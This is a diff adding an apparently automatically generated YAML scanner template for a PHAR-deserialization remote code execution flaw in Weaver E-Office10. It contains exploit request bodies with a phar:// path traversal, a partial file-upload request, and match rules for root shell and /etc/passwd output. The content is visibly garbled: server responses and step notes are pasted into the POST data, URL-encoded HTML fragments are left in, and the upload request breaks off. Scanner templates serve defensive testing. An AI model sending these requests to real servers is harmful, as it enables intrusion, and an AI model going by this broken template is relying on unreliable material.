@@ -1,0 +1,100 @@
+Id:
+VulnIde: 'vuln-Tss-4418'
+Name: '泛微E-Office10版本小于v10.0_20240222 远程代码执行漏洞.poc'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/eoffice10/server/public/api/attachment/path/migrate'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      source_path=&desc_path=phar%3A%2F%2F..%2F..%2F..%2F..%2Fattachment%2F
+      响应：200，返回值：{"status":1,"data":[0,false,0,false,0,0,false,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,13],"runtime":"0.382"}
+      4、通过第一步获取的id触发漏洞
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/eoffice10/server/public/api/empower/import'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      type=tttt&file=263bcfcf49019d4735c62653c5cdbd6c
+      响应：200，返回值:{"status":0,"errors":[{"code":"no_file","message":"\u6ce8\u518c\u6587\u4ef6\u4e0d\u5b58\u5728"}],"runtime":"0.293"}9yM86ESyFBXNDwCh6Nbsxy9wrcQrP25P%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】泛微E-Office10版本小于v10.0_20240222 远程代码执行漏洞.poc
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Ca name="泛微E-Office10版本小于v10.0_20240222-远程代码执行漏洞"%3E%3C/a%3E%3Ch1 id="64b0ba78"%3E泛微E-Office10版本小于v10.0_20240222 远程代码执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-04-07%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：泛微eoffice10协同办公平台是一款专业的office办公的工具软件。软件支持在线多人编辑文件，并且会在第一时间收发协作需求。十分方便快捷，界面简约，布局直观清晰，操作简单，极易上手，是一款不可多得的利器。泛微E-office 10 处理上传的PHAR文件时存在缺陷。攻击者能够上传伪装的PHAR文件到服务器，利用PHP处理PHAR文件时自动进行的反序列化机制来触发远程代码执行。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：app="泛微-EOffice"或body="eoffice_loading_tip" && body="eoffice10"%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /eoffice10/server/public/api/attachment/atuh-file HTTP/1.1
+  Accept: string("*/*")
+  Accept-Encoding: gzip, deflate
+  Content-Type: multipart/form-data; boundary=jzdwsbic
+  --jzdwsbic
+  Content-Disposition: form-data; name="Filedata"; filename="register.inc"
+  Content-Type: ima
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-3170）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=103170
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微E-Office10版本小于v10.0_20240222 远程代码执行漏洞.poc
+    Description: |
+      【语料描述】泛微E-Office10版本小于v10.0_20240222 远程代码执行漏洞.poc
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="paragraphSpacing" content="relax"/%3E%3Ca name="泛微E-Office10版本小于v10.0_20240222-远程代码执行漏洞"%3E%3C/a%3E%3Ch1 id="64b0ba78"%3E泛微E-Office10版本小于v10.0_20240222 远程代码执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E更新时间：2024-04-07%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞编号：%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞说明：泛微eoffice10协同办公平台是一款专业的office办公的工具软件。软件支持在线多人编辑文件，并且会在第一时间收发协作需求。十分方便快捷，界面简约，布局直观清晰，操作简单，极易上手，是一款不可多得的利器。泛微E-office 10 处理上传的PHAR文件时存在缺陷。攻击者能够上传伪装的PHAR文件到服务器，利用PHP处理PHAR文件时自动进行的反序列化机制来触发远程代码执行。%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E漏洞特征：app="泛微-EOffice"或body="eoffice_loading_tip" && body="eoffice10"%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cblockquote%3E%3Cp%3E验证脚本：HTTP%3C/p%3E%3C/blockquote%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /eoffice10/server/public/api/attachment/atuh-file HTTP/1.1
+      Accept: string("*/*")
+      Accept-Encoding: gzip, deflate
+      Content-Type: multipart/form-data; boundary=jzdwsbic
+      --jzdwsbic
+      Content-Disposition: form-data; name="Filedata"; filename="register.inc"
+      Content-Type: ima
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-3170）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-3170)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-3170). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
